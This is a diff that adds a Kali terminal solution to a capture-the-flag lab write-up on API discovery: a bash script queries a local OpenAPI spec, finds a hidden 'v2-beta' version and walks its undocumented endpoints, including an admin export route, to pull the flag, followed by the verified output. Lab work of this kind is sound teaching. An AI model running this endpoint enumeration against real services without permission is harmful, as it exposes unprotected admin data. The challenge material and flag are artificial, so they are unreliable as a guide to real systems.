@@ -144,6 +144,43 @@ $ python3 solves/s05_api.py
 
 **Why it works:** Documentation is not an inventory. Every route that's deployed is reachable whether or not it's documented.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s05 -->
+_File: `challenges/web/scripts/lab/solves/s05_api.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 05 API discovery from a Kali terminal: spec with curl | jq, version hint, walk the hidden version's endpoints.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s $T/openapi.json | jq -r '.paths | keys[]'
+curl -s $T/api/v1/status | jq -c .
+for v in $(curl -s $T/api/v1/status | jq -r '.supported_versions[]'); do
+  for ep in $(curl -s "$T/api/$v/" | jq -r '.endpoints[]?' 2>/dev/null); do
+    echo "[*] $ep"; curl -s "$T$ep" >> /tmp/wk/w05
+  done
+done
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w05 | head -1)"; rm -f /tmp/wk/w05
+```
+<!-- END demo-kali s05 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s05 -->
+```text
+$ bash solves/s05_api.sh
+/api/v1/products
+/api/v1/status
+{"status":"ok","supported_versions":["v1","v2-beta"]}
+[*] /api/v2-beta/products
+[*] /api/v2-beta/admin/export
+[+] FLAG: FLAG{undocumented_is_not_unreachable}
+```
+<!-- END demo-kali-output s05 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
